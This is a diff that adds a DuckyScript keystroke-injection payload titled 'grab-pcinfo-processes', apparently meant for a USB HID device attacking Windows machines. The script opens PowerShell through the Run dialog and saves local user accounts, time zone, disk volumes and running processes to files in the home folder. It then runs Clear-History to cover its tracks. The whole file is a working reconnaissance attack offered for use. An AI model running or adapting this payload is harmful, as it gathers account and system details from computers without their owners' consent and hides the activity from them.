@@ -1,0 +1,38 @@
+REM		Title:       grab-pcinfo-processes
+REM		Author:      HVT
+REM		Target OS:   Windows
+REM		Description: Grabs PC Processes and Basic PC Info
+
+REM set slightly slower delay to ensure notepad picks up input without skipping characters
+DEFAULT_STRING_DELAY 10
+
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell
+DELAY 500
+ENTER
+DELAY 750
+
+STRING chdir ~
+DELAY 500
+ENTER
+STRING New-Item -Name "pcinfo.txt" -ItemType File -ErrorAction SilentlyContinue
+DELAY 500
+ENTER
+STRING Get-LocalUser | Out-File -FilePath "pcinfo.txt" -Append
+DELAY 500
+ENTER
+STRING Get-TimeZone | Out-File -FilePath "pcinfo.txt" -Append
+DELAY 500
+ENTER
+STRING Get-Volume | Out-File -FilePath "pcinfo.txt" -Append
+DELAY 500
+ENTER
+STRING Get-Process | Export-Csv -Path "processes.csv" -NoTypeInformation
+DELAY 500
+ENTER
+STRING Clear-History
+ENTER
+STRING exit
+ENTER
